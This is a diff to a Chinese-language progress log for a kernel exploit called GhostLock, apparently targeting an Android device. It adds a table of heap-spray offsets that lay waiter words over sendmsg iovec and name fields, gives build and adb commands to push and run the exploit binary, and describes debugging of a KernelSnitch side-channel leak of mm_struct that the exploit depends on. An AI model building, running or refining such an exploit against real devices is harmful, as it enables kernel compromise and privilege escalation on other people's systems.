@@ -123,3 +123,37 @@ $CC -O2 -DTARGET_CONFIG_H=\"sh04l/target.h\" -I. -Idevices -Icore -o ghostlock $
 
 仓库的链设计是对的，缺的正是 GhostLock 的写原语能否落地。
 用 `run_gl.sh` 可以对照测试任何一次写原语改动：设备掉线即失败，`alive after Ns` 即通过。
+
+## 7. sendmsg 载体已实现（2026-12-14 14:08）
+
+`fops.c` 新增 `sendmsg_paint_waiter()`，把 `pselect_put_waiter_word()` 收集到的
+waiter 词按**真实布局**画到 `[T-0x190, T-0x140]`：
+
+| waiter 词 | 目标地址 | 落点 |
+|---|---|---|
+| w0 | `T-0x190` | `iov[5].iov_len` |
+| w1 | `T-0x188` | `iov[6].iov_base` |
+| w2 | `T-0x180` | `iov[6].iov_len` |
+| w3 | `T-0x178` | `iov[7].iov_base` |
+| w4 | `T-0x170` | `iov[7].iov_len` |
+| w5..w9 | `T-0x168`..`T-0x140` | `name[0x00,0x08,0x10,0x18,0x20]` |
+
+触发方式：`select()` 之前，若 `CARRIER_SENDMSG=1` 就先调一次 `sendmsg_paint_waiter()`；
+`select()` 原样保留，负责阻塞/时序，它画的 120 字节落在 `[T-0x210, T-0x198)`，
+与 waiter 不重叠、互不破坏。
+
+构建与运行：
+
+```bash
+$CC -O2 -DTARGET_CONFIG_H='"sh04l/target.h"' -I. -Idevices -Icore -o glsm $SRC -pthread
+adb push glsm /data/local/tmp/ && adb shell 'cd /data/local/tmp && CARRIER_SENDMSG=1 ./glsm'
+```
+
+### 当前阻塞点：mm 泄漏不稳定
+
+带载体的版本两次跑到 `prepare_kernel_page retry 1/24` 就一直在 KernelSnitch
+重试循环里（每轮 ~2.5s），**还没走到写入**。设备 60s 存活（不 panic）。
+也就是说：载体改动本身没引入崩溃，但现在卡在更前面的一步 ——
+`mm_struct` 侧信道泄漏的命中率问题（`docs/05` 记录过它曾经修到 3/3，说明是配置/时序敏感）。
+
+下一步应当在**同一次开机内**先确认 KernelSnitch 能稳定命中，再谈载体验证。
